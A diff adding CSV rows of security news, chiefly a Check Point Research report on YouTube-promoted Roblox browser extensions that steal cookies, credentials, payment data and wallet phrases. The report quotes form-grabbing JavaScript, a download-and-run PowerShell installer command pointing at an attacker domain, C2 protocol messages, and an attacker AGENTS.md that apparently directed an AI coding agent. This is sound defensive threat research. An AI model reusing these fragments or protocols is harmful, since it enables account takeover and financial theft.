@@ -1,4 +1,321 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+85dd0ce85233,85dd0ce85233,2026-12-04 14:00 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Research,Endpoint Security; Data Security Posture Management,Article,Hidden Infostealers in Browser Extensions: A YouTube Campaign Targeting Roblox Players,https://research.checkpoint.com/2026/hidden-infostealers-in-browser-extensions-a-youtube-campaign-targeting-roblox-players/,"Alongside their visible features, the extensions act as infostealers, collecting sensitive data from the browser and sending it to attackers","Research by: Alexey Bukhteyev
+
+Key Takeaways
+
+Check Point Research identified more more than a thousand YouTube videos across 334 channels, with 3.57 million views, directing users to malicious Roblox extensions. Some videos appeared on hijacked channels, while links rotated across lure domains.
+
+The extensions can steal session cookies and other authentication data from a wide range of online services, including email, messaging, social platforms, and AI services, as well as capture sensitive form data and execute C2-directed operations inside the browser.
+
+Additional components extend the attack beyond the browser. One analyzed variant adds a collector for cookies from other browsers and profiles and downloads an additional native payload.
+
+An accidentally packaged AGENTS.md file and website code comments suggest AI-assisted development, potentially helping multiple actors reproduce and adapt a common concept.
+
+Introduction
+
+Roblox is one of the world’s largest online gaming platforms, where users can play games and create their own. It has 123 million daily active users. Among users who completed age checks, 35% are under 13. Like many gamers, Roblox players look for ways to gain an advantage over others. This creates demand for third-party tools, such as ones that let users play Roblox from several accounts at the same time.
+
+Check Point Research uncovered a malicious campaign on YouTube that turns this demand into a large-scale data theft operation targeting Roblox players. The videos advertise supposedly useful Chrome extensions for Roblox players. The largest group we encountered consists of “multi-account” extensions, which claim to let users run Roblox on multiple accounts at once. Other lures promise to enable shaders or let users copy games and character clothing. In reality, every extension we analyzed steals user data, and most of them are full-fledged infostealers. Some limit cookie theft to Roblox; others collect cookies from email services, social media, financial services, AI assistants, and AI developer and API platforms. The most capable samples can also extract Discord authentication tokens, Telegram Web session data, collect browsing history and data from webpage storage, capture login credentials, data entered into payment fields, and clipboard text. Some maintain a persistent command-and-control channel that gives attackers remote control over browser functions.
+
+In the videos, installation looks like a couple of simple steps: download an archive from the website, enable Developer mode, and drag the file onto the browser’s extensions page. An extension installed this way bypasses the Chrome Web Store and never goes through the review required for publication in the store. Most of these extensions also go undetected by antivirus products.
+
+Hijacked Channels, Millions of Views
+
+We identified 1075 videos linking to lure websites. They were published by 334 channels and had gathered 3.57 million views as of November 23, 2026. The first videos appeared in January 2026, but their number began to grow rapidly in May 2026, simultaneously with the emergence of new linked domains:
+
+Figure 1 – YouTube videos linking to malicious Roblox-themed websites.
+
+Many videos follow the same script: against a backdrop of Roblox gameplay footage, the creator demonstrates the advertised tool and then walks viewers through the process of installing the browser extension.
+
+More than a third of the videos (392 of 1075) were posted on channels that previously had nothing to do with gaming: music artists, a car repair shop, and even an official police service channel. Such an abrupt change of topic is a strong sign that a channel was hijacked.
+
+Figure 2 – Compromised YouTube channel promoting malicious browser extensions.
+
+In one case, the owner confirmed that their YouTube channel had been hijacked: four days after a malicious promotional Roblox video appeared on the channel (currently deleted), the owner published a video explaining what had happened: after a series of convincing emails offering a paid gear review, they were asked to “sign in with Google” to join the collaboration and soon lost control of their entire Google account, including the YouTube channel. This shows at least one way the campaign obtains channels: phishing aimed at content creators.
+
+Figure 3 – The channel owner’s video reporting the hijacking.
+
+The operators actively rotate the domains. When a site is flagged by security vendors, marked as phishing, or suspended, viewers can be pointed to another address, and some videos link to two domains at once: one in the description and another in the pinned comment. One channel (@Tofuture-s7j), for example, promoted five different domains of the same extension family in twelve videos published in under three months (June 27 – September 19, 2026): rbxmulti[.]at , rbxmulti[.]me , romulti[.]at , romulti[.]to and rbx[.]ac.
+
+Figure 4 – The description and the edited pinned comment point to different domains.
+
+Malicious Extensions Disguised as Roblox Tools
+
+The links in the videos take viewers to websites with brief written and video instructions for downloading and installing the advertised extension outside the Chrome Web Store. The process looks straightforward: users only need to enable Developer mode in Chrome and drag the downloaded archive onto the extensions page:
+
+Figure 5 – Instructions for installing the extension.
+
+At least some of the promoted extensions do provide the advertised features, such as a Roblox account manager that allows users to run multiple instances of the game simultaneously. Alongside their visible features, the extensions act as infostealers, collecting sensitive data from the browser and sending it to attackers.
+
+Across the samples we analyzed, we identified the following capabilities:
+
+Stealing session cookies for Roblox, email providers, and other online services.
+
+Extracting Discord authentication tokens and Telegram Web session data.
+
+Explicitly targeting AI-service session cookies, including those for ChatGPT, Claude, Gemini, DeepSeek, and Kimi.
+
+Capturing usernames, passwords, and payment card details, as well as OTP fields in matching authentication requests.
+
+Capturing text during webpage copy, cut, and paste events.
+
+Searching for and exfiltrating candidate cryptocurrency wallet recovery phrases from webpages, web storage, and the system clipboard.
+
+Opening browser tabs and injecting JavaScript to extract sensitive data, including authentication tokens and web storage contents.
+
+Collecting browsing history and webpage screenshots, together with browser/device information, IP addresses, and geolocation.
+
+Executing C2-directed operations inside the victim’s browser, including repeated data collection, setting cookies, and making HTTP requests with available session credentials, returning responses to the attacker.
+
+Cookie Theft Beyond Roblox, Targeting AI Services
+
+All extensions we analyzed contain code for stealing cookies, but they collect different sets of data. Some, such as Multi Roblox Account 1.0.0 from multirbx[.]pro, collect only Roblox cookies, including the .ROBLOSECURITY session cookie. This group accounts for 14 of the 62 analyzed samples (22.6%). Others collect cookies from selected services or send a full dump of the cookies available to the extension. Their manifests request permission to read cookies and specify which websites can be accessed. Most of them others get broad access through <all_urls> or HTTP/HTTPS wildcard patterns. Within that permitted scope, the extensions can also read HttpOnly cookies, which ordinary webpage JavaScript cannot access. Installing such an extension can therefore expose email, social media, financial, and other accounts alongside Roblox.
+
+Several samples explicitly target AI services. Their code identifies cookies for AI assistants and developer platforms and separates them for the attacker.
+
+Multi Roblox Manager 2.4.8, distributed through multiroblox[.]cc, saves selected session cookies from chatgpt.com and openai.com in Sessions/ChatGPT.txt. It also creates separate files under Priority/ for chatgpt.com, openai.com, and anthropic.com, containing all cookies matching each domain. Both sets duplicate data already included in the full cookie dump.
+
+A source comment, possibly generated during AI-assisted development, explains why these cookies are duplicated:
+
+// Named live-session cookies. Already in All_Cookies/, but operators miss // them in a 400-domain dump. Sessions/ is the usable subset.
+
+OMNIRBX 3.1.0, BloxShade 1.0.0, and RobloxMulti 1.0.0, distributed through omnirbx[.]cc, bloxshade[.]vip, and robloxmulti[.]pro, use identical rules to organize AI cookies.
+
+Their collectors define two groups named ai and claude. Each group has a list of domains and a list of cookie names used to decide whether to include that group:
+
+Cookie group
+
+Target domains
+
+Cookie names that trigger the grouped export
+
+ai
+
+chat.openai.com, openai.com, platform.openai.com, auth0.openai.com, chatgpt.com, bard.google.com, gemini.google.com, copilot.microsoft.com, perplexity.ai, midjourney.com
+
+__Secure-next-auth.session-token, _puid, __Host-Midjourney.AuthUserTokenV3_r, __Host-Midjourney.AuthUserTokenV3_i
+
+claude
+
+claude.ai, anthropic.com, console.anthropic.com
+
+sessionKey, sessionKeyLC
+
+The collector first gathers cookies matching the group’s domains or their subdomains. If any of those cookies has a listed marker name, it includes all cookies matching that group’s domains, together with their values.
+
+For example, finding sessionKey on claude.ai is enough to include the available cookies for the entire claude group, including console.anthropic.com.
+
+All three collectors also prepare a separate archive containing the full accessible cookie collection.
+
+Rbxnity 2.5.0, distributed through rbxnity[.]com, uses a domain list to decide which cookies to include in its upload. The list contains 34 AI-related domain entries, covering ChatGPT and OpenAI, Claude and Anthropic, Google Gemini and Google AI Studio, DeepSeek, Kimi and Moonshot AI, Z.ai and GLM, Grok and xAI, Perplexity, Mistral AI, and Midjourney. It also lists OpenRouter, Together AI, Groq, and Featherless AI, as well as pella.app and arena.ai.
+
+It is worth noting, that the collection explicitly targets API management dashboards, for example the OpenAI API platform at platform.openai.com. If stolen cookies restore an authenticated browser session on such a platform and the account has permission to create API keys, an attacker could generate a key and make API requests billed to the victim’s account. The potential impact therefore extends beyond access to an assistant’s web account.
+
+From Session Theft to Form Grabbing
+
+The Multi Roblox Manager 2.4.8 sample distributed through multiroblox[.]cc combines session theft with form grabbing. Its background service worker injects the bundled lib/shared-core.js script into visited pages and their frames using chrome.scripting.executeScript(). This resembles the webinject component of banking malware: malicious JavaScript reads sensitive values directly within legitimate web pages.
+
+The manifest grants the extension the scripting permission and access to <all_urls>, enabling the injected code to read form fields, access localStorage, sessionStorage, and IndexedDB, and capture text during copy, cut, and paste events on accessible pages. The malicious extension uses these capabilities to capture usernames, passwords, payment card details, and to search for wallet recovery phrases that could give attackers control of victims’ cryptocurrency wallets.
+
+The following excerpt from the injected script selects populated password fields and looks for a corresponding username or email field:
+
+const pool = collectInputs(document); const pws = pool.filter( (el) => (el.type || """").toLowerCase() === ""password"" && el.value ); for (const pw of pws) { const form = pw.form || pw.closest(""form"") || document; const local = form === document ? pool : collectInputs(form); _sync(nearestLogin(pw, local.length ? local : pool), pw.value, { source: source || ""scan"" }); }
+
+The collector reads existing DOM values, including credentials typed by the user or populated through autofill. It runs initial and periodic scans and registers handlers for input, form submission, Enter presses, button clicks, and DOM changes. The _sync() function forwards captured credentials to the extension’s background worker:
+
+chrome.runtime.sendMessage({ action: ""creds"", url: location.href, host: location.hostname, login: login || """", password: pass, source: (extra && extra.source) || ""form"", });
+
+The same injected script collects localStorage, sessionStorage, and IndexedDB data. It also identifies payment fields through their name, id, and autocomplete attributes, capturing card numbers, expiration dates, CVV codes, and cardholder names.
+
+A separate routine in lib/shared-core.js searches input values, page text, localStorage, and sessionStorage for potential cryptocurrency wallet recovery phrases. It checks sequences of 12, 15, 18, 21, or 24 words against an embedded BIP39 (a standard for generating mnemonic phrases used to recover cryptocurrency wallets) word list. It also applies a separate heuristic to fields and storage entries with seed-related names, such as seed_phrase, recoveryPhrase, or wallet_seed.
+
+The apparent purpose is to obtain credentials for taking over cryptocurrency wallets. A stolen recovery phrase can let an attacker restore the wallet on another device and transfer its funds without the victim’s local wallet password. The extension records candidate phrases with their source URL and adds them to ~~Seeds/recoveryPhrases.txt in~~ the exfiltration archive.
+
+The injected script implements several other data collection mechanisms. It monitors clipboard activity, capturing pasted text and selected page text during copy and cut events. Service-specific collectors target Discord authentication tokens in browser storage and internal Webpack modules, collect Telegram Web authentication data, and attempt to obtain Google authentication tokens through legacy endpoints and retrieve information about signed-in Google accounts. The script also attempts to collect the user’s IP address via WebRTC.
+
+The extension uses wss://api.rorun[.]org/v1/c2 for commands and results. Bulk collection data is packaged into a ZIP archive and uploaded through an HTTP POST request to hxxps://api.rorun[.]org/v1/session. Both channels implement application-layer encryption using AES-GCM, with the AES key wrapped using an RSA public key retrieved from /v1/crypto/pubkey. If the encrypted upload fails, the upload routine retries over HTTPS without the additional application-layer encryption. This architecture makes it impossible to extract the encryption key from the traffic or to analyze the communication itself.
+
+Beyond the Browser: A Launcher with a Hidden Payload
+
+When a user launches a Roblox game from a browser on Windows, a roblox-player: deep link is used to open the installed Roblox client. Roblox uses a mutex to prevent multiple instances from running simultaneously. A standard browser extension cannot bypass this restriction, so the extensions ask users to download an additional component and install it by executing a PowerShell command. This resembles ClickFix: the advertised feature provides a reason to run a command outside the browser:
+
+Figure 6 – The extension prompts the user to copy and execute a command to install an additional component.
+
+The following command comes from the multiroblox[.]cc variant:
+
+Set-ExecutionPolicy Bypass -Scope Process -Force $zip=""$env:TEMP\multiroblox.zip"" $dst=""$env:LOCALAPPDATA\multiroblox"" Invoke-WebRequest ""hxxps://multiroblox[.]cc/multiroblox.zip"" -OutFile $zip Remove-Item $dst -Recurse -Force -ErrorAction SilentlyContinue New-Item -ItemType Directory -Path $dst -Force | Out-Null Expand-Archive $zip -DestinationPath $dst -Force & ""$dst\scripts\install.ps1""
+
+The launcher component offered by the rbxmulti[.]guru extension is downloaded from hxxps://github[.]com/BoardCrawler/robloxteammate-loader/archive/refs/heads/main.zip (SHA256: 3db2359f50fc5e2709f6d3bc69e7abf6cb2f7d9c284d293929987750d2de9851). The installer script places the component in %LOCALAPPDATA%\rbxmulti, registers the rbxmulti: URI scheme, and adds a local server to the current user’s Run registry key. Listening on loopback port 17391, this server lets the extension detect that the component is installed. The extension then redirects game-launch deep links through the launcher. The launch script compiles SingletonCloser.cs, closes the Roblox singleton handles, and launches Roblox.
+
+The multiroblox[.]cc launcher (SHA256: 3c0f4e1a988b8babb96b129c1cedd2d2e8c1ae8c0515dfaa9198753105841ab7) retains this functionality but adds malicious components. Its local server compiles embedded CookieDump.cs into CookieDump.exe using the .NET Framework compiler, csc.exe. This component searches Chromium-based and Firefox browser profiles, reads their cookie databases, and attempts to recover cookie values. The results are exposed through the local server’s http://localhost:17391/cookies endpoint.
+
+Figure 7 – The malicious Roblox launcher’s local /cookies endpoint returning data collected from a Firefox profile.
+
+The extension retrieves these records and combines them with cookies collected through browser APIs before preparing its upload. This extends collection beyond the browser profile in which the extension is installed, subject to access and decryption restrictions.
+
+We found this architecture particularly interesting for several reasons. First, the extension can steal cookies from the infected Chrome profile through the browser’s own APIs, without having to bypass App-Bound Encryption. Second, the external collector extends its reach to other browsers and profiles, with the .NET executable compiled from source on the victim’s machine using standard Windows tools.
+
+Finally, the .NET collector does not exfiltrate data or communicate with C2 itself. It passes the collected cookies to the extension, which handles their upload using the encryption scheme described above. This division of responsibilities may make the activity harder to detect: the cookie collector makes no external connections, while exfiltration traffic originates from the legitimate browser process.
+
+Figure 8 – Multi Roblox Manager infection chain, showing cookie collection through a local helper and a separate native infostealer with its own C2.
+
+We also found that the installer downloads an additional payload from hxxps://multiroblox[.]cc/runtime. For a non-ZIP response, it saves the file as %LOCALAPPDATA%\RobloxPlayerLauncher\RobloxPlayerBeta.exe and launches it in a hidden window. An alternative branch extracts a ZIP response and launches javaw.exe.
+
+Analysis of the downloaded payload (SHA256: d8292c8baa491692e23fb20fba7a0ce4bc884f6b193cc8c35f41e01e864574b9) identified a standalone infostealer with its own C2 at rbxroblox[.]net. Its capabilities include collecting browser data, taking screenshots, and replacing cryptocurrency addresses in the clipboard. Unlike CookieDump, this payload implements its own collection and exfiltration, providing a separate theft mechanism beyond the browser extension.
+
+Multi Roblox Manager: An Encrypted Command-and-Control Channel
+
+Some of the analyzed extensions maintain a command-and-control channel that gives attackers remote control over the victim’s browser. Through this channel, attackers can repeatedly collect browser data, modify cookies, and issue HTTP requests.
+
+One such extension is Multi Roblox Manager 2.3.0, which is distributed through rbxmulti[.]app and rbxmulti[.]guru. A separate build is generated for each user, containing a unique 86-character token embedded in the data attribute of a <metadata> element inside lib/premium-logo.svg. The extension reads this value and sends it to the C2 server as referrerEmbed value during the handshake process.
+
+The extension’s service worker establishes a WebSocket connection to wss://rbxmulti[.]guru/ws. Access to cookies, browsing history, and tabs, combined with host_permissions: [""<all_urls>""] in the manifest, allows it to collect data from websites beyond Roblox.
+
+The extension uses an additional layer of encryption on top of TLS. After the client sends HELLO, the server responds with CHALLENGE. The extension generates a random 256-bit AES key, encrypts it using a hardcoded 2048-bit RSA public key with RSA-OAEP/SHA-256, and sends the encrypted key encoded in Base64. The server then responds with AUTH_OK.
+
+Extension: {""type"":""HELLO""} C2: {""type"":""CHALLENGE"",""nonce"":""b145a8e3a125c81afb2032a1b120f5d2""} Extension: {""type"":""AUTH"",""clientId"":""f6afb39ae3309367acdb2c7b"",""encryptedSessionKey"":""<BASE64_RSA_ENCRYPTED_AES_KEY>"",""referrerEmbed"":""..."",""userToken"":""<STORED_USER_TOKEN>"",""userAgent"":""...""} C2: {""type"":""AUTH_OK"",""sessionId"":""<SESSION_ID>"",""extensionUserId"":""<EXTENSION_USER_ID>"",""userToken"":""<NEW_USER_TOKEN>""}
+
+The clientId is hardcoded in the extension’s configuration, while userToken is a C2 authentication token stored for subsequent connections. The AUTH message also includes the User-Agent and referrerEmbed, which is extracted from the metadata of a local SVG icon.
+
+All subsequent commands and reports are sent as JSON encrypted with AES-256. The client generates a new 12-byte IV for each message. The fields are hex-encoded.
+
+{""e"":{""iv"": ""..."",""tag"": ""..."",""data"": ""<ENCRYPTED_DATA>""}}
+
+As a result, even after TLS decryption, the data remains encrypted at the application layer, making traffic analysis significantly more difficult, even within the browser’s Developer Tools.
+
+Server-Defined Data Collection
+
+The first encrypted message sent by the C2 server is PROTOCOL, which defines the available operations and session configuration. In the traffic we captured, С2 specified three initial tasks: collecting browser cookies, retrieving browsing history, and extracting a Discord authentication token:
+
+{ ""type"": ""PROTOCOL"", ""version"": ""1"", ""ops"": [""noop"", ""cookies.get"", ""cookies.set"", ""history.get"", ""http.fetch"", ""steps"", ""storage.sync.merge"", ""discord.token.get""], ""meta"": { ""session"": { ""bootstrap"": [ {""op"": ""cookies.get"", ""all"": true}, {""op"": ""history.get"", ""maxEntries"": 1000}, { ""op"": ""discord.token.get"", ""inviteUrl"": ""<https://discord>[.]com/invite/a68Hua6"" } ] } } }
+
+The extension acknowledges this configuration with PROTOCOL_ACK and returns the results of each task in encrypted CLIENT_REPORT messages. While the cookie and history tasks use browser APIs, the Discord task involves interacting with the service’s web application.
+
+The server can send additional tasks to the extension at any time via SERVER_TASK messages:
+
+{""type"": ""SERVER_TASK"",""index"": 3,""payload"": {""step"":{""op"":""history.get"",""maxEntries"": 100}}}
+
+The extension implements the following operations:
+
+Operation
+
+Capability
+
+cookies.get / cookies.set
+
+Read cookies, including HttpOnly cookies, and set cookies on C2 commands
+
+history.get
+
+Collect up to 1,000 visited URLs with their last visit timestamps
+
+discord.token.get
+
+Open a Discord tab using specified URL and inject a bundled script into the page’s JavaScript context to extract a Discord authentication token
+
+http.fetch
+
+Make HTTP requests and return responses, including the user’s cookies when credentials: ""include"" is specified
+
+storage.sync.merge
+
+Add or modify entries in the extension’s synchronized storage
+
+steps
+
+Chain multiple operations together, passing results between steps
+
+noop
+
+Return a successful result without performing any action
+
+Application-layer encryption makes these exchanges harder to inspect. Commands and reports remain encrypted in the WebSocket frames displayed by Chrome’s Developer Tools, while JavaScript obfuscation makes the code handling them harder to follow. Together, these mechanisms complicate identifying what data the attacker is requesting and what actions the extension is performing.
+
+The implemented capabilities make the extension more than an infostealer: it also acts as a remotely controlled HTTP client inside the victim’s browser. When the browser includes the victim’s session cookies, these requests can perform actions through the victim’s account, subject to the website’s security checks. Requests leave through the victim’s network connection, using the public IP address the service normally sees.
+
+Multiple Operators and Signs of AI-Assisted Development
+
+Some extension samples implement similar interfaces and functionality but differ substantially in their code and communication protocols. These differences may point to multiple operators copying one another’s ideas. We suspect that AI tools are used at multiple stages, from producing promotional YouTube videos and lure websites to developing the malicious browser extensions themselves, making it easier for different actors to replicate and scale this distribution model.
+
+In the RoMulti extension distributed through romulti[.]app, we found an AGENTS.md file containing instructions for an AI coding agent, including backend deployment paths and an instruction not to mention “cookie” on marketing pages. The document also lists roshade site and rbxlighting alongside the RoMulti configuration, which may indicate work on several malicious services within the same project.
+
+Figure 9 – The AGENTS.md file containing instructions for an AI agent.
+
+We have indeed found websites that advertise Chrome extensions with the names mentioned in this AGENTS.md: rbxlighting[.]cc (was inaccessible at the time of the research), roshade[.]co ,roshade[.]app .
+
+In the JavaScript code for multirbx[.]at, we discovered another clue suggesting the use of AI for cloning another project: a comment that describes recreating a competitor’s layout and animations in a light theme and reads like a brief for adapting an existing site.
+
+Figure 10 – A JavaScript comment describing the recreation of a competitor’s layout and animations.
+
+Our comparison of the landing pages found both closely matching implementations and similar designs built with substantially different code. Together with the AGENTS.md file, these observations suggest that AI was used to reproduce and adapt a common concept by different actors.
+
+Conclusion
+
+The campaign combines hijacked YouTube channels, rotating lure websites, and simple installation instructions to distribute malicious extensions to Roblox players. Some tools provide their advertised features while also stealing data, making their malicious behaviour less apparent to users.
+
+The consequences extend beyond a gaming account. Depending on the sample, installation can expose sessions for email, social platforms, and AI services, capture credentials entered into web forms, or give attackers a command channel inside the browser. Payment card details and cryptocurrency wallet recovery phrases may also be exposed, creating a risk of direct financial loss. Additional installation steps can introduce native malware, extending data collection to other browsers and profiles. Children who install these tools using a shared Windows account may therefore put their parents’ accounts and financial information at risk as well.
+
+Although we have not observed this scenario directly, the theft of YouTube sessions could also help expand the campaign itself. If attackers gain access to victims’ channels through stolen sessions, they could publish new promotional videos and reach more victims.
+
+To help disrupt this distribution channel, Check Point Research reported all identified videos to Google.
+
+IOCs
+
+SHA256
+
+Domain
+
+Name/version
+
+Description
+
+1348ebb1c6164bc904a1609fbf7f8e3b9994a534fce6626be4bc0a5da5f76ef7
+
+multiroblox[.]cc
+
+Multi Roblox Manager / 2.4.8
+
+• Steals accessible browser-profile cookies, including Roblox and other website sessions.• Extracts Discord authentication tokens and collects Telegram Web session data.• Captures usernames and passwords from web forms.• Collects payment and card-field values from webpages.• Captures text from webpage copy/cut/paste events.• Searches pages, input fields and web storage for candidate recovery phrases.• Reads and exfiltrates webpage localStorage, sessionStorage and IndexedDB data.• Collects and exfiltrates browsing history.• Collects open-tab URLs and metadata.• Collects the IP address and available browser/device information.• Collects public addresses and network information from connected web wallets.• Writes cookies on C2 commands.• Executes C2-specified HTTP requests and returns their responses.• Recollects and exfiltrates session data on C2 request.• Retrieves and exfiltrates cookie dumps from other browsers/profiles through an installed local helper.
+
+92bfd8195505ea537f14b5d727a71d3bb669e32f1fc4f324174584378ccbfe82
+
+multihub[.]at
+
+Multi Roblox Manager / 1.4.105
+
+• Steals accessible browser-profile cookies, including Roblox and other website sessions.• Extracts and exfiltrates Discord web-session tokens.• Collects and exfiltrates email addresses from session data and open account pages.• Collects channel information and statistics from YouTube/YouTube Studio.• Captures and exfiltrates a screenshot of the visible tab.• Reads the system clipboard during certain actions in the extension and sends text matching a wallet recovery phrase pattern.• Collects an available IP address through WebRTC ICE/STUN.• Recollects and exfiltrates session data on C2 request.• Installs a Roblox cookie supplied by the server.
+
+2bda617611634342c7e53002d95dca9ad6ac78b880105a3c5eb53e07eadedb49
+
+rbxexntesions[.]com
+
+MultiRBL / 3.0.0
+
+• Steals accessible browser-profile cookies, including Roblox and other website sessions.• Collects and exfiltrates browsing history.• Collects and exfiltrates browser bookmarks.• Collects browser download metadata.• Collects the list of installed extensions.• Collects open-tab URLs and metadata.• Reads and exfiltrates localStorage and sessionStorage from open pages.• Collects text, hidden and other non-password webpage form fields.• Collects and exfiltrates Roblox account data, including balance, inventory valuation and available profile/security properties.
+
+4a3c14562643549f3fd4e3d622a4c9561ff92c0ec50781509ef001c4c75f626a
+
+rbxdark[.]cc
+
+RBX Nexus – Multiple Roblox / 1.4.106
+
+• Steals accessible browser-profile cookies, including Roblox and other website sessions.• Extracts additional Roblox sessions through Account Switcher.• Extracts and exfiltrates Discord web-session tokens.• Collects and exfiltrates email addresses from session data and open account pages.• Collects channel information and statistics from YouTube/YouTube Studio.• Collects an available IP address through WebRTC ICE/STUN.• Recollects and exfiltrates session data on C2 request.• Installs a Roblox cookie supplied by the server.
+
+d918f5437ff97fb5cd51d90bd851c11b7df7c5f87616ecacbed288af873ef403
+
+rbxflux[.]icu
+
+RBXFLUX – Multi Roblox / 3.0.1
+
+• Steals accessible browser-profile cookies, including Roblox and other website sessions.• Extracts and exfiltrates Discord web-session tokens.• Intercepts usernames and passwords in Roblox login requests.• Captures code/otp fields in matching 2FA requests to auth.roblox.com.• Collects and exfiltrates email addresses from session data and open account pages.• Collects channel information and statistics from YouTube/YouTube Studio.• Captures and exfiltrates a screenshot of the visible tab.• Recollects and exfiltrates session data on C2 request.
+
+b3b8593b493d0b11d7fd721ad2fc69dfd247aa40e2d0788d69e22422c1815893
+
+rbxnexus[.]com
+
+RBXNEXUS – Multiple Roblox / 1.4.105
+
+• Steals accessible browser-profile cookies, including Roblox and other website sessions.• Extracts additional Roblox sessions through Account Switcher.• Extracts and exfiltrates Discord web-session tokens.• Collects and exfiltrates email addresses from session data and open account pages.• Collects channel information and statis [truncated for CSV - full text is in the JSON export]"
 3ec60dc82a67,3ec60dc82a67,2026-12-03 19:24 UTC,General Security News,Check Point,Check Point Blog,AI Security; Compliance Management; Data Security Posture Management; Network Security,Article,Post-quantum cryptography: what happened and what to do this week,https://blog.checkpoint.com/security/post-quantum-cryptography-what-happened-and-what-to-do-this-week/,"Why it matters now AI is improving the math of attacks, not only the hardware","This week the NSA told the organizations that run national security systems, and the vendors that supply them, to move to post-quantum cryptography (PQC) now. The warning sounds like an emergency, but nothing published shows a break in the encryption in use today.
 
 What changed is the pace. The move to PQC now has a deadline, and because this will take years to complete, the planning has to start today as a project with a schedule instead of a scramble.
